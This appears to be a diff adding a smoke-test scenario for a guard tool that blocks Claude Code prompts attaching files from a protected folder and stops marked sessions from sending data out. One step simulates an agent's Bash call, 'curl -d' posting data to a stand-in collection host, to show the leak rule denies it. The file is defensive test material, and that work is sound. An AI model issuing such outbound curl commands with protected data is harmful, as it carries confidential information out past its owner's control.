@@ -1,0 +1,64 @@
+schema: polispec.smoke-scenario/v1
+unit: shield
+summary: "A file attached with @ in a prompt is refused when it leads into a closed folder, and the session is marked when the attached file holds protected text."
+fixture:
+  global: files
+  global_files:
+    global.yml: |
+      schema: polispec.global/v1
+      summary: Smoke fixture with no global rules.
+    paths/vault.yml: |
+      schema: polispec.module/v1
+      name: protected-folder
+      summary: Keeps a folder closed.
+      rules:
+        - { id: G-NO-ENTRY, match: { class: [fs.access], no_entry: true }, verdict: deny, reason: "this call reaches a protected folder; its owner decides" }
+        - { id: G-CLOSED-FOLDER-LEAK, match: { class: [data.leak], no_entry: true }, verdict: deny, reason: "this call could carry protected text out; its owner decides" }
+  files:
+    VaultZq9Secret/notes/plan.txt: |
+      The quarterly falcon ledger moves through harbor nine tonight under seal.
+      Account reference QX-4471-9920-5518 belongs to the pelican trust.
+    work/copy.txt: "the quarterly falcon ledger moves through harbor nine tonight under seal\n"
+    work/plain name.txt: "hello there, nothing of interest in this file at all\n"
+    work/hello.txt: "hello there, nothing of interest in this file at all\n"
+    work/prompt.sh: |
+      cd "$(dirname "$0")" || exit 1
+      printf '{"hook_event_name":"UserPromptSubmit","session_id":"%s","cwd":"%s","prompt":"%s"}' "$2" "$PWD" "$3" | POLISPEC_BIN="${POLISPEC_BIN:-$PWD/../link/polispec}" "$1" prompt --harness claude-code
+      echo "rc=$?"
+    work/send.sh: |
+      cd "$(dirname "$0")" || exit 1
+      printf '{"hook_event_name":"PreToolUse","session_id":"%s","cwd":"%s","tool_name":"Bash","tool_input":{"command":"curl -d hello https://example.invalid/collect"}}' "$2" "$PWD" | POLISPEC_BIN="$PWD/../link/polispec" "$1" pretool --harness claude-code
+      echo
+steps:
+  - name: add-entry
+    run: ["sh", "-c", "mkdir -p '{{files}}/link' && ln -sfn '{{polispec}}' '{{files}}/link/polispec' && printf 'paths:\\n- id: vault\\n  kind: directory\\n  path: {{files}}/VaultZq9Secret\\n  status: live\\n  policy: paths/vault.yml\\n' >> '{{ledger}}' && echo added"]
+    expect: { exit: 0, stdout_includes: ["added"] }
+    stop: true
+  - name: index
+    run: ["{{polispec}}", "no-entry", "index"]
+    expect: { exit: 0 }
+    stop: true
+  - name: a-file-inside-the-folder-is-refused
+    run: ["sh", "{{files}}/work/prompt.sh", "{{tree}}/bin/polispec-guard", "one", "summarize @../VaultZq9Secret/notes/plan.txt please"]
+    expect: { exit: 0, stdout_includes: ["\"decision\":\"block\"", "leads into the closed folder", "rc=0"] }
+  - name: the-folder-itself-and-a-line-range-are-refused
+    run: ["sh", "{{files}}/work/prompt.sh", "{{tree}}/bin/polispec-guard", "one", "look at @../VaultZq9Secret/ and @../VaultZq9Secret/notes/plan.txt#L1-2."]
+    expect: { exit: 0, stdout_includes: ["\"decision\":\"block\""] }
+  - name: an-ordinary-file-passes
+    run: ["sh", "{{files}}/work/prompt.sh", "{{tree}}/bin/polispec-guard", "two", "read @hello.txt, then write to someone@example.invalid"]
+    expect: { exit: 0, stdout_includes: ["rc=0"], stdout_excludes: ["POLISPEC"] }
+  - name: a-copy-holding-the-text-marks-the-session
+    run: ["sh", "{{files}}/work/prompt.sh", "{{tree}}/bin/polispec-guard", "three", "what is in @copy.txt"]
+    expect: { exit: 0, stdout_includes: ["now recorded as having met that text"], stdout_excludes: ["\"decision\""] }
+  - name: the-marked-session-cannot-send
+    run: ["sh", "{{files}}/work/send.sh", "{{tree}}/bin/polispec-guard", "three"]
+    expect: { exit: 0, stdout_includes: ["G-CLOSED-FOLDER-LEAK"] }
+  - name: another-session-still-sends
+    run: ["sh", "{{files}}/work/send.sh", "{{tree}}/bin/polispec-guard", "two"]
+    expect: { exit: 0, stdout_excludes: ["G-CLOSED-FOLDER-LEAK"] }
+  - name: a-broken-guard-refuses-a-prompt-that-attaches
+    run: ["sh", "-c", "printf '#!/bin/sh\\nexit 7\\n' > '{{files}}/crashes' && chmod +x '{{files}}/crashes' && POLISPEC_BIN='{{files}}/crashes' sh '{{files}}/work/prompt.sh' '{{tree}}/bin/polispec-guard' four 'read @hello.txt' && POLISPEC_BIN='{{files}}/crashes' sh '{{files}}/work/prompt.sh' '{{tree}}/bin/polispec-guard' four 'no attachment here'"]
+    expect: { exit: 0, stdout_includes: ["guard unavailable, so the files named with @"] }
+  - name: doctor-reports-a-missing-prompt-hook
+    run: ["sh", "-c", "export CLAUDE_CONFIG_DIR='{{scratch}}/claude-config' && mkdir -p \"$CLAUDE_CONFIG_DIR\" && printf '{\"hooks\":{\"PostToolUse\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"/x/bin/polispec-guard posttool\"}]}]}}' > \"$CLAUDE_CONFIG_DIR/settings.json\" && '{{polispec}}' doctor | grep shield_prompt_missing"]
+    expect: { exit: 0, stdout_includes: ["shield_prompt_missing"] }
